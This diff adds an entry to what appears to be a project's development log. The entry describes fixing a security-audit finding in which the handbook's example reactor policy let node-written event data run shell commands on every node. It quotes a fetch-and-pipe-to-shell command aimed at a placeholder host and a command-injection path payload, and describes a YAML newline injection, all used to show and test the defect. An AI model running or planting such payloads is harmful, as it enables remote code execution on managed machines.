@@ -61976,6 +61976,32 @@ To judge `N@group` on what it expands to, the policy carries the hub's nodegroup
 - `halite-hub ssh` runs with the hub's authority and is not authorized by the policy at all (5.563 says so). It was not changed.
 - Nothing ran against a real hub, the API or a fleet. The refusal's HTTP status through `halite-api` was not checked.
 
+### 5.840 The handbook's reactor example gave a node's events `cmd.run` on every node (2026-12-14)
+
+Finding 13 of the 2026-12-10 security audit (`THREAT-MODEL.md`, W3; `contrib/examples/handbook/automation/hub-reactor-policy.yaml`, `reactor/config-changed.sls`, handbook chapter 20). The half of the finding about `data['id']` was fixed by 5.821: a node's event now always carries the certificate's node as `id`.
+
+**The defect.** Chapter 20 is where an operator learns to write a reactor, and its example is what gets copied. The example policy bound `reactor:watch` to `cmd.run` on `'*'`. The policy cannot limit `cmd.run`'s positional arguments, so the role ran any command on any node. The example reaction then built its command from the event: `echo "{{ data['path'] }} changed on {{ node }}" >> /tmp/halite-reactions.log`. A `filechanges` event's body is written by the node, so the node chose that shell line. It also put `path:` into the YAML as bare text, so a path holding a newline could add YAML of its own, up to a reaction of the node's choosing. The role was the last check, and it allowed everything.
+
+**Shown.**
+- `halite-hub policy test` on main's example policy, built from this commit's parent: `reactor:watch '*' cmd.run 'curl -s http://x/p | sh'` gave `allowed by role "watch" rule 0`.
+- In `internal/hub`, main's reaction rendered for a body `path` of `/etc/motd"; id > /tmp/pwned; echo "` sent `cmd.run` to the sending node with `echo "/etc/motd"; id > /tmp/pwned; echo " changed on web1.example" >> /tmp/halite-reactions.log`. Since 5.821 that job goes only to the node that sent the event, so on main the shell half harms that node alone.
+- The YAML half was **not** shown on main's reaction. The path appears there twice, so an injected top-level reaction is a duplicate key and the render fails (`duplicate mapping key "pwn"`); a payload that avoids that was not looked for. With this change's reaction and the quoting removed, the path appears once, and the injected `local.cmd.run` against `'*'` rendered as a second reaction. Only the new policy refused it (`no rule in [watch] permits cmd.run against "*"`). Under main's role it would have been dispatched to every node.
+
+`TestTheHandbookReactorExampleRunsNothingANodeWrites` reads both example files from the tree. On main's files it fails four ways: the role allows `cmd.run` on `'*'`, each of the first two events renders two reactions, and the third fails to render. Broken on purpose: with `yaml_dquote` removed, the newline payload renders two reactions; with `cmd.run` on `'*'` back in the role, the role check fails. Restored, it passes.
+
+**The change.** The reaction announces the change with `runner.event.send` and runs nothing on a node. Its `path` goes through `yaml_dquote`. The example role holds `event.send` and nothing else. Chapter 20 says why: a reactor's role is the last check between an event a node wrote and what runs. It also points at the self-repairing file in chapter 24, which holds `state.apply` to one SLS with `allow_sls`. `TestTheHandbookReactionsDispatchWhatChapterTwentyOneSays` now requires that config-changed sends no `cmd.run`.
+
+**Run.** On 2026-12-14, on macOS 26.7.3 (arm64), unprivileged, with binaries built from this change (it changes no Go outside tests): `halite-hub serve` on 127.0.0.1 with the example reactor and the example role added to an administrator's policy, and a `halite-node connect` enrolled as `db1.lab`, with a `filechanges` beacon on a file in a scratch directory.
+- `policy test` and `runner reactor.test` gave the output chapter 20 now quotes.
+- The beacon's event dispatched one `event.send`, and `halite/audit/config_changed` carried `_principal: reactor:watch`.
+- `halite-node event send halite/beacon/filechanges/evil` with a body of `id: web1.lab` and the newline payload as `path` produced one `event.send`, announcing `node: db1.lab` with the path as one string. `jobs list` showed no other job.
+- Chapter 20 shows the file as `/tmp/halite-watched.txt` and the reaction under `/etc/halite/reactor`, where the run used scratch directories. Nothing else in the quoted output was changed.
+
+**Not verified.**
+- An estate that copied the old example keeps it. Nothing finds a deployed role with `cmd.run` on `'*'` bound to a `reactor:` principal; `doctor` does not look.
+- The node ran unprivileged on macOS, not as root, and not on FreeBSD or Linux.
+- The other examples in `contrib/examples/handbook/automation` were read, not run, for the same pattern. `self-heal.sls` names a fixed SLS and puts nothing from the event into its arguments.
+
 ## 6. Everything else not started
 
 ### 6.1 Delivery phases
